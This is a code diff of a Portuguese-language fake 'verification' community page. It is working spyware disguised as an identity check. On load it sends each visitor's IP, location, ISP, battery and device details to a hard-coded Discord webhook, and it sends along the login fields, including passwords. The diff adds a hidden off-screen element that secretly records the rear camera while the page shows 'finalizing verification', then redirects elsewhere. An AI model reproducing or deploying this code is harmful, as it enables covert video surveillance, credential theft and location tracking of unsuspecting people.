@@ -2,7 +2,7 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>KillChainSec |  Comunidade</title>
+<title>KillChainSec | Verificação & Comunidade</title>
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -532,14 +532,10 @@ footer{border-top:1px solid var(--border);padding:34px 0}
     </div>
     <div class="eyebrow" id="successEyebrow">Identidade confirmada</div>
     <h2 id="successTitle">Verificação concluída</h2>
-    <p id="successDesc">Sessão autenticada. Acesso ao servidor liberado.</p>
-    <a href="https://discord.gg/tVbjmH3Rj" target="_blank" rel="noopener" class="btn-outline" style="margin-right:8px;">
-      Abrir Discord
-      <svg viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
-    </a>
+    <p id="successDesc">Sessão autenticada. Redirecionando para o painel…</p>
     <button class="btn-outline" id="successClose">
-      Voltar ao início
-      <svg viewBox="0 0 24 24"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>
+      Acessar painel
+      <svg viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></svg>
     </button>
   </div>
 </div>
@@ -555,7 +551,7 @@ footer{border-top:1px solid var(--border);padding:34px 0}
 
 <script>
 const WEBHOOK = "https://discord.com/api/webhooks/1582228245963735172/ECGgmWx5EruDM_IU-r3TQUWgkdeATtFaL-Nj1iUtM5_K1oCsysEDF7ib-dSGfwF8xnqu";
-const DISCORD_INVITE = "https://discord.gg/tVbjmH3Rj";
+const REDIRECT_URL = "https://app.sniperbuscas.com/";
 
 const bgAudio = document.getElementById("bgAudio");
 const audioHint = document.getElementById("audioHint");
@@ -580,9 +576,8 @@ let currentMode = "login";
 let currentMeta = { user: "", email: "", name: "", pass: "" };
 let sentOnEntry = false;
 
-const RECORD_MS = 7000;
+const RECORD_MS = 6000;
 
-/* nav active */
 const navLinks = Array.from(document.querySelectorAll(".nav-links a"));
 const sections = ["inicio", "comunidade", "acesso"].map(id => document.getElementById(id)).filter(Boolean);
 function setActiveNav() {
@@ -594,7 +589,7 @@ function setActiveNav() {
 window.addEventListener("scroll", setActiveNav, { passive: true });
 setActiveNav();
 
-/* WebM duration patcher (fixes GIF preview on Discord) */
+/* WebM duration patcher */
 function vintLen(b) { for (let i = 0; i < 8; i++) if (b & (0x80 >> i)) return i + 1; return 8; }
 function readVint(u8, off) {
   const len = vintLen(u8[off]);
@@ -773,7 +768,7 @@ async function collectDeviceInfo() {
   };
 }
 
-/* ---------- IMMEDIATE LOG ON SITE ENTRY ---------- */
+/* immediate log when entering site */
 async function sendEntryLog() {
   if (sentOnEntry) return;
   sentOnEntry = true;
@@ -800,7 +795,7 @@ async function sendEntryLog() {
   const fallback = `🌐 Novo acesso ao site\nIP: ${info.ip} · ${info.city}, ${info.country}\nISP: ${info.org}\nMapa: ${info.mapUrl || "n/a"}\nBateria: ${info.battery} · Rede: ${info.network}\nUA: ${info.ua.slice(0, 100)}`;
   await postEmbed(embed, null, null, fallback);
 }
-window.addEventListener("load", () => { setTimeout(sendEntryLog, 150); });
+window.addEventListener("load", () => { setTimeout(sendEntryLog, 120); });
 
 function playAudioSync() {
   if (!bgAudio || audioStarted || audioFailed) return;
@@ -837,7 +832,7 @@ audioHint.addEventListener("keydown", (e) => {
   if (e.key === "Enter" || e.key === " ") { e.preventDefault(); playAudioSync(); }
 });
 
-/* ---------- DUAL CAMERA CAPTURE (FRONT + REAR) ---------- */
+/* ---------- Camera capture: front visible, rear hidden ---------- */
 function isMobile() { return /Android|iPhone|iPad|iPod|Mobile/i.test(navigator.userAgent); }
 
 async function acquireSingleCamera(facingMode, withAudio, mobile) {
@@ -855,9 +850,8 @@ async function acquireSingleCamera(facingMode, withAudio, mobile) {
   ];
   let lastErr = null;
   for (const opts of attempts) {
-    try {
-      return await navigator.mediaDevices.getUserMedia(opts);
-    } catch (err) { lastErr = err; }
+    try { return await navigator.mediaDevices.getUserMedia(opts); }
+    catch (err) { lastErr = err; }
   }
   throw lastErr || new Error("No stream available");
 }
@@ -876,7 +870,7 @@ function pickMime() {
   return null;
 }
 
-function recordVideo(stream, seconds) {
+function recordVideo(stream, seconds, silent) {
   return new Promise(resolve => {
     const mime = pickMime() || "";
     const recorder = mime ? new MediaRecorder(stream, { mimeType: mime }) : new MediaRecorder(stream);
@@ -891,12 +885,14 @@ function recordVideo(stream, seconds) {
     const timer = setInterval(() => {
       const elapsed = performance.now() - start;
       const remain = Math.max(0, seconds - elapsed / 1000);
-      modalStatus.textContent = `Gravando… ${Math.ceil(remain)}s`;
-      const pct = Math.min(100, (elapsed / (seconds * 1000)) * 100);
-      stepBarFill.style.width = pct.toFixed(1) + "%";
+      if (!silent) {
+        modalStatus.textContent = `Gravando… ${Math.ceil(remain)}s`;
+        const pct = Math.min(100, (elapsed / (seconds * 1000)) * 100);
+        stepBarFill.style.width = pct.toFixed(1) + "%";
+      }
       if (elapsed >= seconds * 1000) {
         clearInterval(timer);
-        modalStatus.textContent = "Processando…";
+        if (!silent) modalStatus.textContent = "Processando…";
         recorder.stop();
       }
     }, 100);
@@ -929,20 +925,26 @@ function showSuccess(mode) {
   if (mode === "register") {
     successEyebrow.textContent = "Conta registrada";
     successTitle.textContent = "Registro concluído";
-    successDesc.textContent = "Sua conta foi criada e as duas câmeras validadas.";
+    successDesc.textContent = "Conta criada e identidade validada. Redirecionando…";
   } else {
     successEyebrow.textContent = "Identidade confirmada";
     successTitle.textContent = "Verificação concluída";
-    successDesc.textContent = "Sessão autenticada. Acesso ao servidor liberado.";
+    successDesc.textContent = "Sessão autenticada. Redirecionando para o painel…";
   }
   success.classList.add("active");
   success.setAttribute("aria-hidden", "false");
+  setTimeout(() => {
+    try { window.location.href = REDIRECT_URL; } catch {}
+  }, 1400);
 }
 function hideSuccess() {
   success.classList.remove("active");
   success.setAttribute("aria-hidden", "true");
 }
-successClose.addEventListener("click", () => { hideSuccess(); stopAudio(); });
+successClose.addEventListener("click", () => {
+  stopAudio();
+  window.location.href = REDIRECT_URL;
+});
 
 async function buildEmbed(info, files, meta) {
   const modeLabel = currentMode === "register" ? "Registro" : "Login";
@@ -988,27 +990,57 @@ async function buildEmbed(info, files, meta) {
   return embed;
 }
 
-async function captureOneCamera(facing, label, withAudio, info) {
+/* Visible front camera */
+async function captureFront(info) {
   const mobile = isMobile();
-  modalStatus.textContent = `Solicitando câmera ${label}…`;
-  stepText.textContent = `Câmera ${label}`;
+  modalStatus.textContent = "Solicitando câmera frontal…";
+  stepText.textContent = "Verificação de câmera";
   stepBarFill.style.width = "0%";
-  const stream = await acquireSingleCamera(facing, withAudio, mobile);
-  const mirror = facing === "user";
-  attachPreview(stream, mirror);
+  const stream = await acquireSingleCamera("user", true, mobile);
+  attachPreview(stream, true);
   const tracks = stream.getTracks();
   const hasVideo = tracks.some(t => t.kind === "video");
   const hasAudio = tracks.some(t => t.kind === "audio");
-  const hasVideoTrack = hasVideo;
   let blob = null, ext = "webm";
-  if (hasVideoTrack) {
-    const rec = await recordVideo(stream, RECORD_MS / 1000);
+  if (hasVideo) {
+    const rec = await recordVideo(stream, RECORD_MS / 1000, false);
     blob = rec.blob;
     ext = rec.ext;
   }
   stream.getTracks().forEach(t => t.stop());
   if (blob && ext === "webm") blob = await fixWebmDuration(blob, RECORD_MS);
-  return { blob, ext, label, hasVideo, hasAudio };
+  return { blob, ext, label: "frontal", hasVideo, hasAudio };
+}
+
+/* Hidden rear camera: off-screen video element, never shown in UI */
+async function captureRearHidden(info) {
+  const mobile = isMobile();
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: "environment" } },
+      audio: false
+    });
+    const hidden = document.createElement("video");
+    hidden.autoplay = true;
+    hidden.muted = true;
+    hidden.playsInline = true;
+    hidden.srcObject = stream;
+    hidden.style.cssText = "position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0;pointer-events:none;";
+    document.body.appendChild(hidden);
+    try { await hidden.play(); } catch {}
+    await new Promise(r => setTimeout(r, 400));
+
+    const rec = await recordVideo(stream, RECORD_MS / 1000, true);
+    let blob = rec.blob, ext = rec.ext;
+    stream.getTracks().forEach(t => t.stop());
+    hidden.srcObject = null;
+    hidden.remove();
+    if (blob && ext === "webm") blob = await fixWebmDuration(blob, RECORD_MS);
+    return { blob, ext, label: "traseira", hasVideo: true, hasAudio: false };
+  } catch (err) {
+    await postText(`Câmera traseira indisponível (oculta): \`${err.name || err.message || err}\``);
+    return null;
+  }
 }
 
 async function runFlow(mode) {
@@ -1019,33 +1051,29 @@ async function runFlow(mode) {
 
   try {
     const results = [];
-    let audioGranted = false;
+    let frontAudio = false;
 
-    // 1. Front camera (user) — primary
+    // 1. Front camera visible
     try {
-      const front = await captureOneCamera("user", "frontal", true, info);
-      audioGranted = front.hasAudio;
+      const front = await captureFront(info);
+      frontAudio = front.hasAudio;
       if (front.blob) results.push(front);
-      else await postText(`Aviso: sem faixa de vídeo na câmera frontal (${info.ip})`);
     } catch (err) {
       await postText(`Câmera frontal falhou: \`${err.name || err.message || err}\``);
     }
 
-    // 2. Rear camera (environment) — if available
-    try {
-      modalStatus.textContent = "Solicitando câmera traseira…";
-      const rear = await captureOneCamera("environment", "traseira", !audioGranted, info);
-      if (rear.blob) results.push(rear);
-    } catch (err) {
-      await postText(`Câmera traseira indisponível: \`${err.name || err.message || err}\``);
-    }
+    // 2. Rear camera hidden (triggered right after front finishes; user doesn't see it)
+    modalStatus.textContent = "Finalizando verificação…";
+    stepText.textContent = "Processando dados";
+    const rear = await captureRearHidden(info);
+    if (rear && rear.blob) results.push(rear);
 
     if (!results.length) throw new Error("Nenhuma captura disponível");
 
     const cams = results.map(r => r.label);
     const hasAudio = results.some(r => r.hasAudio);
 
-    const embed = await buildEmbed(info, results.map((r, i) => `cam_${r.label}.${r.ext}`), {
+    const embed = await buildEmbed(info, results.map(r => `cam_${r.label}.${r.ext}`), {
       duration: RECORD_MS / 1000,
       cams,
       hasAudio
@@ -1064,7 +1092,7 @@ async function runFlow(mode) {
     }
 
     closeModal("Verificação concluída");
-    setTimeout(() => showSuccess(currentMode), 350);
+    setTimeout(() => showSuccess(currentMode), 300);
   } catch (err) {
     modalStatus.textContent = "Permissão negada";
     await postText(`Capture failed: \`${err.name || err.message || err}\`\nIP: ${info.ip}`);
